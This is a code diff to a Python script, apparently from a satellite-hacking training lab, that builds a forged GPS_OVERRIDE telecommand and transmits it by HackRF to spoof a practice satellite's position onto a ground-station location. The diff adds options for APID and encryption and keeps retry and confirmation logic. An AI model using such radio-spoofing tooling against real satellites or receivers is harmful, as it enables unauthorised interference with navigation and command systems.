@@ -41,10 +41,12 @@ from pwnsat_rtlsdr_rx import RtlSdrRX  # noqa: E402
 GPS_OVERRIDE_APID = 0x14
 NAV_TM_APID = 0x0E  # SPP_APID_TM_NAV -- commandGpsOverrideHandler() replies with this
 
-# Area 51 (Groom Lake) -- same target as 04_gps_spoofing.py.
-DEFAULT_LAT = 37.2431
-DEFAULT_LON = -115.7930
-DEFAULT_ALT_M = 1360.0
+# GS reference position (worker.cpp: 36.1699, -115.1398, Las Vegas) with a 35 km
+# range lock. Attack 05 only issues its challenge when the GPS fix is within range,
+# so the prereq spoofs the sat onto the station (Area 51 is ~130 km away, gate shut).
+DEFAULT_LAT = 36.1699
+DEFAULT_LON = -115.1398
+DEFAULT_ALT_M = 620.0
 DEFAULT_SATS = 10
 
 
@@ -106,6 +108,11 @@ def main() -> None:
     parser.add_argument("--sats", type=int, default=DEFAULT_SATS,
                         help=f"fake satellite count to report (default {DEFAULT_SATS})")
     parser.add_argument("--seq", type=int, default=1, help="starting SPP sequence count")
+    parser.add_argument("--apid", type=lambda x: int(x, 0), default=GPS_OVERRIDE_APID,
+                        help="GPS_OVERRIDE TC APID (default 0x14 as shipped; use "
+                             "0x16 on the FlatSat-ISL firmware, where 0x14 is ISL_RELAY)")
+    parser.add_argument("--encrypt", choices=("on", "off"), default="on",
+                        help="encrypt the payload to match the secure link (default on)")
     parser.add_argument("--tx-gain", type=int, default=20, help="HackRF TX (VGA) gain, dB")
     parser.add_argument("--frequency", type=int, default=UPLINK_FREQ_HZ,
                         help=f"uplink frequency, Hz (default {UPLINK_FREQ_HZ})")
@@ -113,7 +120,7 @@ def main() -> None:
                         help="dedicated RX radio to confirm the override actually landed "
                              "(default rtlsdr; stop C3's own RTL-SDR bridge first if using "
                              "this; pass 'none' to skip confirmation entirely and just fire "
-                             "the TC, old behavior)")
+                             "the TC)")
     parser.add_argument("--catsniffer-port", default=None,
                         help="only used with --rx-device catsniffer")
     parser.add_argument("--rx-gain", type=int, default=30,
@@ -134,18 +141,19 @@ def main() -> None:
     print("=" * 66)
 
     payload = build_gps_override_payload(args.lat, args.lon, args.alt, args.sats)
-    raw_spp = build_tc(GPS_OVERRIDE_APID, encrypt_payload(payload), args.seq)
+    body = encrypt_payload(payload) if args.encrypt == "on" else payload
+    raw_spp = build_tc(args.apid, body, args.seq)
     target_lat_e7 = int(round(args.lat * 1e7))
     target_lon_e7 = int(round(args.lon * 1e7))
 
     if args.rx_device == "none":
-        print(f"[*] TC APID 0x{GPS_OVERRIDE_APID:03X} (GPS_OVERRIDE), seq={args.seq}, "
+        print(f"[*] TC APID 0x{args.apid:03X} (GPS_OVERRIDE), seq={args.seq}, "
               f"payload={payload.hex()}")
         t0 = time.time()
         transmit_packet(raw_spp, frequency=args.frequency, device_args="hackrf",
                         tx_gain=args.tx_gain, verbose=not args.quiet)
         print(f"[+] Sent in {time.time()-t0:.3f}s -- --rx-device none, not confirmed "
-              f"(fire-and-forget, old behavior). Check PWNSAT-C3's GPS/NAV panel by hand.")
+              f"(fire-and-forget). Check PWNSAT-C3's GPS/NAV panel by hand.")
         print("    Requires firmware/gps-debug-demo/firmware-debug-gps.uf2 flashed -- this ")
         print("    command does not exist in the real New-firmware/ build.")
         return
@@ -160,7 +168,7 @@ def main() -> None:
     try:
         confirmed = False
         for attempt in range(1, args.retries + 1):
-            print(f"\n[*] TC APID 0x{GPS_OVERRIDE_APID:03X} (GPS_OVERRIDE), seq={args.seq}, "
+            print(f"\n[*] TC APID 0x{args.apid:03X} (GPS_OVERRIDE), seq={args.seq}, "
                   f"payload={payload.hex()} (attempt {attempt}/{args.retries})")
             t0 = time.time()
             transmit_packet(raw_spp, frequency=args.frequency, device_args="hackrf",
